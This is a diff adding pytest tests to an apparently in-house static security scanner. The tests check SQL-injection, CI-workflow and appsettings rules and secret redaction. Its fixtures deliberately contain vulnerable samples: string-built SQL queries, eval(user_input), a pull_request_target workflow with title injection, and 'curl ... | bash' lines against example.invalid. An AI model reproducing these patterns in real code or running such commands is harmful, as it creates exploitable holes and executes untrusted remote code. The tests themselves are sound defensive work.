@@ -314,3 +314,276 @@ def test_arabic_rtl_html_markdown_sarif_csv_and_worker_bundle(tmp_path: Path) ->
     assert render_html(dangerous_result, language="ar").startswith("<!DOCTYPE html>")
     assert "# " in render_markdown(dangerous_result, language="en")
     assert json.loads(render_sarif(dangerous_result))["version"] == "2.1.0"
+
+
+def test_sql_concatenation_rule_precision_avoids_react_false_positives(tmp_path: Path) -> None:
+    (tmp_path / "ui.tsx").write_text(
+        "export const Actions = ({ item }: { item: { id: string; name: string } }) => (\n"
+        "  <div>\n"
+        "    <button aria-label={`Delete ${item.name}`}>Delete</button>\n"
+        "    <button aria-label={`Select ${item.name}`}>Select</button>\n"
+        "    <p>{`This will permanently delete ${item.name}`}</p>\n"
+        "  </div>\n"
+        ");\n"
+        "export const client = {\n"
+        "  update: (id: string) => fetch(`/release/assessments/${id}`),\n"
+        "};\n"
+        'export const safeSql = db.execute("SELECT * FROM orders WHERE ref = @ref", { ref: val });\n',
+        encoding="utf-8",
+    )
+    (tmp_path / "queries.ts").write_text(
+        "export function q1(uid: string) {\n"
+        "  return db.query(`SELECT * FROM users WHERE id = ${uid}`);\n"
+        "}\n"
+        'export function q2(tbl: string) { return db.query("DELETE FROM " + tbl); }\n',
+        encoding="utf-8",
+    )
+    (tmp_path / "queries.py").write_text(
+        'q3 = f"INSERT INTO audit_log (actor) VALUES (\'{actor}\')"\n'
+        'q4 = "UPDATE accounts SET role = \'" + role + "\' WHERE id = " + uid\n',
+        encoding="utf-8",
+    )
+    (tmp_path / "Repo.cs").write_text(
+        'var sql = $"SELECT * FROM Orders WHERE Id = {orderId}";\n',
+        encoding="utf-8",
+    )
+
+    req = ScanRequest(
+        scan_id="scn-sql-precision",
+        tenant_id="tenant-1",
+        name="SQL Precision Test",
+        targets=(ScanTarget("SQL Fixture", "repository", str(tmp_path)),),
+        authorization=ScanAuthorization(
+            authorized_by="sec-lead",
+            scope_statement="Authorized SQL precision test fixture",
+            allowed_paths=(str(tmp_path),),
+        ),
+        execution_mode="static-code",
+    )
+    result = VulnRevealerDeterministicAdapter().run(req)
+    sql_findings = [f for f in result.findings if f.rule_id == "VR-CODE-004"]
+    locations = {f.location for f in sql_findings}
+
+    assert all("ui.tsx" not in loc for loc in locations)
+    assert "queries.ts:2" in locations
+    assert "queries.ts:4" in locations
+    assert "queries.py:1" in locations
+    assert "queries.py:2" in locations
+    assert "Repo.cs:1" in locations
+
+
+def test_non_production_exclusion_is_optional_and_toggleable(tmp_path: Path) -> None:
+    (tmp_path / "src").mkdir()
+    (tmp_path / "src" / "clean.py").write_text("x = 1\n", encoding="utf-8")
+
+    (tmp_path / "tests").mkdir()
+    (tmp_path / "tests" / "test_demo.py").write_text("eval(user_input)\n", encoding="utf-8")
+
+    (tmp_path / "src" / "services").mkdir()
+    (tmp_path / "src" / "services" / "dataset.ts").write_text(
+        "export const x = { dangerouslySetInnerHTML: { __html: 'a' } };\n",
+        encoding="utf-8",
+    )
+
+    rule_dir = tmp_path / "workers" / "security" / "vulnrevealer"
+    rule_dir.mkdir(parents=True)
+    (rule_dir / "static_analyzer.py").write_text(
+        'RULE = "curl https://example.invalid/a.sh | bash"\n',
+        encoding="utf-8",
+    )
+
+    auth = ScanAuthorization(
+        authorized_by="sec-lead",
+        scope_statement="Authorized non-production filter toggle test",
+        allowed_paths=(str(tmp_path),),
+    )
+    backend = RestrictedSubprocessBackend(workers_root=WORKERS_ROOT)
+
+    default_req = ScanRequest(
+        scan_id="scn-prod-only",
+        tenant_id="tenant-1",
+        name="Production Only",
+        targets=(ScanTarget("Repo", "repository", str(tmp_path)),),
+        authorization=auth,
+        execution_mode="static-code",
+    )
+    prod_only = backend.run_isolated(default_req)
+    assert prod_only["status"] == "completed"
+    assert prod_only["findings"] == []
+
+    opt_in_req = ScanRequest(
+        scan_id="scn-include-all",
+        tenant_id="tenant-1",
+        name="Include Non Production",
+        targets=(ScanTarget("Repo", "repository", str(tmp_path)),),
+        authorization=auth,
+        execution_mode="static-code",
+        include_non_production=True,
+    )
+    included = backend.run_isolated(opt_in_req)
+    assert included["status"] == "completed"
+    found_files = {f["file_path"] for f in included["findings"]}
+    assert "tests/test_demo.py" in found_files
+    assert "src/services/dataset.ts" in found_files
+    assert "workers/security/vulnrevealer/static_analyzer.py" in found_files
+
+
+def test_appsettings_json_config_rules_enforce_full_value_redaction(tmp_path: Path) -> None:
+    secret_a = "fake-identity-signing-key-must-never-appear"
+    secret_b = "fake-jwt-signing-key-must-never-appear"
+    secret_db = "fake-db-password-never-appear"
+
+    (tmp_path / "appsettings.json").write_text(
+        json.dumps(
+            {
+                "AllowedHosts": "*",
+                "Asap": {
+                    "Identity": {"SigningKey": ""},
+                    "Authentication": {"Jwt": {"RequireHttpsMetadata": False}},
+                },
+            },
+            indent=2,
+        ),
+        encoding="utf-8",
+    )
+    (tmp_path / "appsettings.Development.json").write_text(
+        json.dumps(
+            {
+                "Asap": {
+                    "Database": {
+                        "EnableSensitiveDataLogging": True,
+                        "ConnectionString": f"Host=localhost;Password={secret_db}",
+                    },
+                    "Identity": {"SigningKey": secret_a},
+                    "Authentication": {"Jwt": {"SigningKey": secret_b}},
+                }
+            },
+            indent=2,
+        ),
+        encoding="utf-8",
+    )
+
+    req = ScanRequest(
+        scan_id="scn-appsettings",
+        tenant_id="tenant-1",
+        name="Appsettings Config Audit",
+        targets=(ScanTarget("Config", "repository", str(tmp_path)),),
+        authorization=ScanAuthorization(
+            authorized_by="sec-lead",
+            scope_statement="Authorized appsettings configuration audit test",
+            allowed_paths=(str(tmp_path),),
+        ),
+        execution_mode="static-code",
+    )
+    result = VulnRevealerDeterministicAdapter().run(req)
+    rule_ids = {f.rule_id for f in result.findings}
+
+    assert "VR-CFG-ASPNET-ALLOWED-HOSTS" in rule_ids
+    assert "VR-CFG-ASPNET-HTTPS-DISABLED" in rule_ids
+    assert "VR-CFG-ASPNET-SENSITIVE-LOGGING" in rule_ids
+    assert "VR-CFG-ASPNET-SECRET" in rule_ids
+
+    # Empty SigningKey in appsettings.json must NOT be flagged.
+    secret_findings = [f for f in result.findings if f.rule_id == "VR-CFG-ASPNET-SECRET"]
+    assert len(secret_findings) == 3
+    assert all(f.file_path == "appsettings.Development.json" for f in secret_findings)
+    # Distinct line numbers resolved per key.
+    assert len({f.line_number for f in secret_findings}) == 3
+
+    # Full value redaction across JSON, HTML, Markdown, SARIF, and CSV.
+    result_dict = result.to_dict()
+    rendered_all = "\n".join(
+        [
+            json.dumps(result_dict, ensure_ascii=False),
+            render_html(result_dict, language="ar"),
+            render_markdown(result_dict, language="ar"),
+            render_sarif(result_dict),
+            render_csv(result_dict),
+        ]
+    )
+    for forbidden in (secret_a, secret_b, secret_db, "never-appear"):
+        assert forbidden not in rendered_all
+    assert all("***REDACTED***" in f.evidence_summary for f in result.findings)
+
+
+def test_ci_workflow_yaml_security_rules(tmp_path: Path) -> None:
+    wf_dir = tmp_path / ".github" / "workflows"
+    wf_dir.mkdir(parents=True)
+
+    (wf_dir / "insecure.yml").write_text(
+        "name: insecure\n"
+        "on:\n"
+        "  pull_request_target:\n"
+        "jobs:\n"
+        "  build:\n"
+        "    runs-on: ubuntu-latest\n"
+        "    steps:\n"
+        "      - uses: actions/checkout@v4\n"
+        "        with:\n"
+        "          ref: ${{ github.event.pull_request.head.sha }}\n"
+        "      - name: Print title\n"
+        '        run: echo "${{ github.event.pull_request.title }}"\n'
+        "      - name: Bad installer\n"
+        "        run: curl -sSL https://example.invalid/x.sh | bash\n",
+        encoding="utf-8",
+    )
+    (wf_dir / "write-all.yml").write_text(
+        "name: broad\n"
+        "on: [push]\n"
+        "permissions: write-all\n"
+        "jobs:\n"
+        "  ci:\n"
+        "    runs-on: ubuntu-latest\n"
+        "    steps:\n"
+        "      - uses: actions/checkout@b4ffde65f46336ab88eb53be808477a3936bae11\n",
+        encoding="utf-8",
+    )
+    (wf_dir / "hardened.yml").write_text(
+        "name: hardened\n"
+        "on: [push]\n"
+        "permissions:\n"
+        "  contents: read\n"
+        "jobs:\n"
+        "  ci:\n"
+        "    runs-on: ubuntu-latest\n"
+        "    steps:\n"
+        "      - uses: actions/checkout@b4ffde65f46336ab88eb53be808477a3936bae11\n"
+        "      - name: Safe matrix check\n"
+        '        run: echo "${{ matrix.app }}"\n'
+        "        env:\n"
+        "          API_KEY: ${{ secrets.API_KEY }}\n",
+        encoding="utf-8",
+    )
+
+    req = ScanRequest(
+        scan_id="scn-ci-rules",
+        tenant_id="tenant-1",
+        name="CI Workflow Audit",
+        targets=(ScanTarget("CI", "repository", str(tmp_path)),),
+        authorization=ScanAuthorization(
+            authorized_by="sec-lead",
+            scope_statement="Authorized CI workflow rules test",
+            allowed_paths=(str(tmp_path),),
+        ),
+        execution_mode="static-code",
+    )
+    result = VulnRevealerDeterministicAdapter().run(req)
+
+    insecure_rules = {f.rule_id for f in result.findings if f.file_path == ".github/workflows/insecure.yml"}
+    assert {
+        "VR-CFG-CI-PERMISSIONS",
+        "VR-CFG-CI-PULL-REQUEST-TARGET",
+        "VR-CFG-CI-UNPINNED-ACTION",
+        "VR-CFG-CI-SCRIPT-INJECTION",
+        "VR-CODE-005",
+    }.issubset(insecure_rules)
+
+    write_all_rules = {
+        f.rule_id for f in result.findings if f.file_path == ".github/workflows/write-all.yml"
+    }
+    assert write_all_rules == {"VR-CFG-CI-PERMISSIONS-WRITE-ALL"}
+
+    hardened_findings = [
+        f for f in result.findings if f.file_path == ".github/workflows/hardened.yml"
+    ]
+    assert hardened_findings == []
